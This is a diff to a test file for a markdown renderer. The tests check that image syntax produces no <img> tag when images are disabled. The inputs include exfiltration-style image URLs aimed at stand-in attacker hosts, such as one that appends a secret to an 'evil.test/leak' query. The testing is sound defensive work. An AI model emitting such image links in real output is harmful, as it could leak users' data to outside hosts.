@@ -29,7 +29,12 @@ test('markdown link syntax with a javascript: URL gets no live href', () => {
 test('images can be disabled', () => {
   // With images off the syntax becomes an ordinary link. A link is only fetched if a person
   // clicks it, so nothing loads automatically; the check is that no <img> is emitted.
-  const html = render('![x](https://evil.example/q?s=SECRET)', { images: false });
-  assert.ok(!/<img/i.test(html), html);
+  assert.equal(render('![alt text](https://evil.test/leak?q=secret)', { images: false }),
+    '<p dir="auto">alt text</p>\n');
+  assert.equal(render('[![badge](https://evil.test/b.png)](https://x.com)', { images: false }),
+    '<p dir="auto"><a href="https://x.com">badge</a></p>\n');
+  assert.equal(render('![](data:image/png;base64,AAAA)', { images: false }), '<p dir="auto"></p>\n');
   assert.ok(render('![x](https://evil.example/a.png)').includes('<img'), 'default still renders images');
+  assert.throws(() => render('x', { images: 'false' }), TypeError);
+  assert.throws(() => render('x', 'false'), TypeError);
 });
